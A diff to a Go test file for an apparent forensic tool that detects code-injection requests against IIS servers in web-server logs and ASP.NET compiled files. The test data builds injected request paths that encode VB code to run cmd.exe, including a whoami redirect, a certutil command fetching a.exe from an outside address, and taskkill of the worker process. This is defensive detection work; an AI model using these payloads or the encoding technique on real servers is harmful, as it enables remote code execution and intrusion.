@@ -15,16 +15,55 @@ import (
 
 // The parts of a path that injects code, as an IIS log holds it: a space
 // written as "+", a curly quotation mark and a line separator. No path
-// here works as a request.
+// here works as a request: each lacks the session token and the query.
 const (
 	lineSep = "\u2028"
 	carrier = "/.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.1.2_none_0a1b/default.aspx"
 	other   = "/.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9.9_none_ffff/default.aspx"
 )
 
-// injecting is the path of a request that starts a program with arguments.
+// built is a string as code writes it in a path, which holds no slash and
+// no angle bracket: each by its number, and a backslash as the slash the
+// server turns back into one.
+func built(text string) string {
+	var parts []string
+	plain := ""
+	flush := func() {
+		if plain != "" {
+			parts, plain = append(parts, "\u201c"+plain+"\u201d"), ""
+		}
+	}
+	for _, r := range text {
+		switch r {
+		case '/', '<', '>', '|':
+			flush()
+			parts = append(parts, fmt.Sprintf("Chr(%d)", r))
+		case '\\':
+			plain += "/"
+		default:
+			plain += string(r)
+		}
+	}
+	flush()
+	return strings.Join(parts, "&")
+}
+
+// starting is the statement that starts a program with arguments.
+func starting(program, arguments string) string {
+	return "Diagnostics.Process.Start(\u201c" + program + "\u201d," + built(arguments) + ")"
+}
+
+// compiled is code as it is read: with the quotation mark a reader writes,
+// and each slash as the backslash the server compiles.
+func compiled(code string) string {
+	return strings.NewReplacer("\u201c", `"`, "\u201d", `"`, "/", `\`).Replace(code)
+}
+
+// injecting is the path of a request that starts a program with arguments:
+// the lines that close the method the path stands in, the code, and those
+// that open the method again.
 func injecting(program, arguments, page string) string {
-	code := []string{"Shared Sub New()", "Process.Start(\u201c" + program + "\u201d,\u201c" + arguments + "\u201d)", "End Sub", "Sub R(__ctrl)"}
+	code := []string{"#If P=0", "End Sub", "Shared Sub New", starting(program, arguments), "End Sub", "Sub R(__ctrl)", "#Const P=1", "#EndIf", "'"}
 	return "/:\u201d,1)" + lineSep + strings.Join(code, lineSep) + page
 }
 
@@ -58,11 +97,13 @@ func TestBuildReadsInjectedCode(t *testing.T) {
 		log      = "inetpub/logs/LogFiles/W3SVC1/u_ex261209.log"
 		record   = "Temporary ASP.NET Files/root/5b1f9a2c/d07e3b61/default.aspx.cdcab7d2.compiled"
 		assembly = "Temporary ASP.NET Files/root/5b1f9a2c/d07e3b61/App_Web_default.aspx.cdcab7d2.kq3xw0ah.dll"
+		source   = "Temporary ASP.NET Files/root/5b1f9a2c/d07e3b61/App_Web_default.aspx.cdcab7d2.kq3xw0ah.0.vb"
 		put      = "Windows/Temp/o_k3x9qa.txt"
 		page     = "inetpub/wwwroot/default.aspx"
+		redirect = `/c whoami > C:\Windows\TEMP\o_k3x9qa.txt 2>&1`
 	)
-	whoami := injecting("cmd.exe", `/c whoami > C:\Windows\TEMP\o_k3x9qa.txt 2>&1`, carrier)
-	elsewhere := injecting("cmd.exe", `/c whoami > C:\Windows\TEMP\o_k3x9qa.txt 2>&1`, other)
+	whoami := injecting("cmd.exe", redirect, carrier)
+	elsewhere := injecting("cmd.exe", redirect, other)
 	fetch := injecting("cmd.exe", "/c certutil -urlcache -f http://198.51.100.200/a.exe a.exe", carrier)
 	held := strings.NewReplacer("&", "&amp;", ">", "&gt;").Replace(whoami)
 	texts := map[string]string{
@@ -73,6 +114,8 @@ func TestBuildReadsInjectedCode(t *testing.T) {
 			iis("14:21:09", "203.0.113.77", "/o_k3x9qa.txt", 200) +
 			iis("14:25:02", "203.0.113.9", fetch, 500),
 		record: `<?xml version="1.0" encoding="utf-8"?>` + "\n" + `<preserve resultType="3" virtualPath="` + held + `" assembly="App_Web_default.aspx.cdcab7d2.kq3xw0ah" />`,
+		// The line directive holds the path on disk, where each slash of the request is a backslash.
+		source: "Option Strict Off\n" + `#ExternalSource("C:\inetpub\wwwroot` + strings.ReplaceAll(whoami, "/", `\`) + `",1)` + "\n",
 		put:    "iis apppool\\defaultapppool\n",
 		page:   "<%@ Page Language=\"C#\" %>\n",
 	}
@@ -81,6 +124,7 @@ func TestBuildReadsInjectedCode(t *testing.T) {
 		{Path: log, Role: evidence.Output},
 		{Path: record, Role: evidence.Other, Modified: made},
 		{Path: assembly, Role: evidence.Other, Note: evidence.Binary, Modified: made, Strings: []string{"~" + whoami}},
+		{Path: source, Role: evidence.Other, Modified: made},
 		{Path: put, Role: evidence.Output, Modified: made},
 		{Path: page, Role: evidence.Other},
 	}, texts)
@@ -102,7 +146,7 @@ func TestBuildReadsInjectedCode(t *testing.T) {
 		got, want any
 	}{
 		{"form", first.Form, "NemesIIS"},
-		{"code", first.Code, `Process.Start("cmd.exe","/c whoami > C:\Windows\TEMP\o_k3x9qa.txt 2>&1")`},
+		{"code", first.Code, compiled(starting("cmd.exe", redirect))},
 		{"commands", first.Commands, []string{`cmd.exe /c whoami > C:\Windows\TEMP\o_k3x9qa.txt 2>&1`}},
 		{"tools", first.Tools, []string{"cmd.exe", "whoami"}},
 		{"requests", first.Requests.Count, 2},
@@ -112,15 +156,15 @@ func TestBuildReadsInjectedCode(t *testing.T) {
 		{"clients", first.Clients, []string{"203.0.113.77"}},
 		{"statuses", first.Statuses, []int{404, 500}},
 		{"pages", len(first.Pages), 2},
-		{"held", first.Held, []string{assembly, record}},
+		{"held", first.Held, []string{source, assembly, record}},
 		{"wrote", first.Wrote, []string{put}},
 		{"commands of the second", second.Commands, []string{"cmd.exe /c certutil -urlcache -f http://198.51.100.200/a.exe a.exe"}},
 		{"clients of the second", second.Clients, []string{"203.0.113.9"}},
 		{"held of the second", len(second.Held) + len(second.Wrote), 0},
 		{"tools of the log", s.Tools, []string{"cmd.exe", "whoami", "certutil"}},
 		{"outputs of the log", s.Outputs, []string{put}},
-		{"asks of the log", s.Asks, []string{assembly, record, put}},
-		{"activities of the log", activities(s), []string{"FileDownload", "CodeInjectionRequest"}},
+		{"asks of the log", s.Asks, []string{source, assembly, record, put}},
+		{"activities of the log", activities(s), []string{"FileDownload", "ProcessStart", "CodeInjectionRequest"}},
 	} {
 		if fmt.Sprint(tt.got) != fmt.Sprint(tt.want) {
 			t.Errorf("%s = %v, want %v", tt.name, tt.got, tt.want)
@@ -140,13 +184,13 @@ func TestBuildReadsInjectedCode(t *testing.T) {
 		if hit.Name != "CodeInjectionRequest" {
 			continue
 		}
-		want := `2026-12-09T14:21:06Z 203.0.113.77 GET 404 /:",1); Shared Sub New(); Process.Start("cmd.exe","/c whoami > C:\Windows\TEMP\o_k3x9qa.txt 2>&1"); End Sub; Sub R(__ctrl)/.../`
+		want := `2026-12-09T14:21:06Z 203.0.113.77 GET 404 /:",1); #If P=0; End Sub; Shared Sub New; Diagnostics.Process.Start("cmd.exe",Chr(47)&"c whoami "&Chr(62)&" C:/Windows/TEMP/o_k3x9qa.txt 2"`
 		if hit.Lines != 3 || !strings.HasPrefix(hit.Evidence[0].Text, want) {
 			t.Errorf("CodeInjectionRequest shows %d lines, the first %q", hit.Lines, hit.Evidence[0].Text)
 		}
 	}
 	// A file that holds the code shows what the code starts, and the requests that carry it use the file.
-	for _, path := range []string{record, assembly} {
+	for _, path := range []string{record, assembly, source} {
 		h := steps[path]
 		if len(h.Holds) != 1 || h.Holds[0].Code != first.Code || !slices.Equal(h.Holds[0].Tools, []string{"cmd.exe", "whoami"}) {
 			t.Errorf("%s holds %+v, want the code of the first injection", path, h.Holds)
@@ -203,16 +247,22 @@ func TestBuildBoundsInjectedCode(t *testing.T) {
 // httpErr is a line of the error log of HTTP.sys of 9 December 2026, as a
 // server that names its fields writes it.
 func httpErr(clock, client, target, status, reason string) string {
-	return fmt.Sprintf("2026-12-09 %s %s 50000 192.0.2.20 443 HTTP/1.1 GET %s - %s - %s -\n", clock, client, target, status, reason)
+	return fmt.Sprintf("2026-12-09 %s %s 50000 192.0.2.20 443 HTTP/1.1 GET %s - - %s - %s - TCP - -\n", clock, client, target, status, reason)
 }
 
 const httpErrHead = "#Software: Microsoft HTTP API 2.0\n" +
-	"#Fields: date time c-ip c-port s-ip s-port cs-version cs-method cs-uri streamid sc-status s-siteid s-reason s-queuename\n"
+	"#Fields: date time c-ip c-port s-ip s-port cs-version cs-method cs-uri streamid streamid_ex sc-status s-siteid s-reason s-queuename" +
+	" transport fault-code extended-fault-code\n"
 
-// sentRaw is a path as a client sends it, which the error log copies where
-// HTTP.sys does not parse it.
+// sentRaw is a path as a client sends it with each character by its number,
+// which HTTP.sys refuses and the error log copies.
 func sentRaw(path string) string {
-	return strings.NewReplacer(" ", "%20", lineSep, "%E2%80%A8", "\u201c", "%E2%80%9C", "\u201d", "%E2%80%9D").Replace(path)
+	return strings.NewReplacer(" ", "%20", "#", "%23", lineSep, "%u2028", "\u201c", "%u201c", "\u201d", "%u201d").Replace(path)
+}
+
+// sentEncoded is a path as a client sends it, in UTF-8.
+func sentEncoded(path string) string {
+	return strings.NewReplacer(" ", "%20", "#", "%23", lineSep, "%E2%80%A8", "\u201c", "%E2%80%9C", "\u201d", "%E2%80%9D").Replace(path)
 }
 
 // A request HTTP.sys answered itself is an attempt: its code is listed and
@@ -239,8 +289,8 @@ func TestBuildReadsRefusedRequests(t *testing.T) {
 			httpErr("14:20:58", "203.0.113.77", sentRaw(whoami), "400", "URL") +
 			httpErr("14:21:02", "203.0.113.77", sentRaw(whoami), "400", "URL") +
 			httpErr("14:22:00", "203.0.113.78", sentRaw(keys), "400", "BadRequest") +
-			httpErr("14:41:05", "203.0.113.9", strings.ReplaceAll(stop, " ", "+"), "-", "Connection_Abandoned_By_AppPool"),
-		record: `<preserve virtualPath="` + whoami + `" assembly="App_Web_kq3xw0ah" />`,
+			httpErr("14:41:05", "203.0.113.9", sentEncoded(stop), "-", "Connection_Abandoned_By_AppPool"),
+		record: `<preserve virtualPath="` + strings.ReplaceAll(whoami, "&", "&amp;") + `" assembly="App_Web_kq3xw0ah" />`,
 	}
 	steps := map[string]Step{}
 	for _, s := range Build([]evidence.File{{Path: log, Role: evidence.Output}, {Path: record, Role: evidence.Other}}, texts, tables).Steps {
@@ -262,7 +312,7 @@ func TestBuildReadsRefusedRequests(t *testing.T) {
 		{"reasons of the second", s.Injections[1].Reasons, []string{"BadRequest"}},
 		{"refused of the third", s.Injections[2].Refused, 0},
 		{"tools of the log", s.Tools, []string{"cmd.exe", "taskkill"}},
-		{"activities of the log", activities(s), []string{"CodeInjectionRequest", "RefusedInjectionRequest"}},
+		{"activities of the log", activities(s), []string{"ProcessStart", "CodeInjectionRequest", "RefusedInjectionRequest"}},
 		{"asks of the log", len(s.Asks), 0},
 		{"requests that use the file", steps[record].Requests.Count, 0},
 	} {
@@ -274,12 +324,13 @@ func TestBuildReadsRefusedRequests(t *testing.T) {
 		first := hit.Evidence[0]
 		switch hit.Name {
 		case "RefusedInjectionRequest":
-			want := "2026-12-09T14:20:58Z 203.0.113.77 GET 400:URL /:\u201d,1)%E2%80%A8Shared Sub New()"
+			want := "2026-12-09T14:20:58Z 203.0.113.77 GET 400:URL /:%u201d,1)%u2028#If P=0%u2028End Sub%u2028Shared Sub New%u2028Diagnostics.Process.Start(%u201ccmd.exe%u201d,Chr(47)"
 			if hit.Lines != 3 || !strings.HasPrefix(first.Text, want) || first.By[0].Value != "203.0.113.77" {
 				t.Errorf("RefusedInjectionRequest shows %d lines, the first %q by %v", hit.Lines, first.Text, first.By)
 			}
 		case "CodeInjectionRequest":
-			want := `2026-12-09T14:41:05Z 203.0.113.9 GET -:Connection_Abandoned_By_AppPool /:",1); Shared Sub New(); Process.Start("cmd.exe","/c taskkill /f /im w3wp.exe")`
+			want := `2026-12-09T14:41:05Z 203.0.113.9 GET -:Connection_Abandoned_By_AppPool /:",1); #If P=0; End Sub; Shared Sub New; ` +
+				`Diagnostics.Process.Start("cmd.exe",Chr(47)&"c taskkill "&Chr(47)&"f "`
 			if hit.Lines != 1 || !strings.HasPrefix(first.Text, want) {
 				t.Errorf("CodeInjectionRequest shows %d lines, the first %q", hit.Lines, first.Text)
 			}
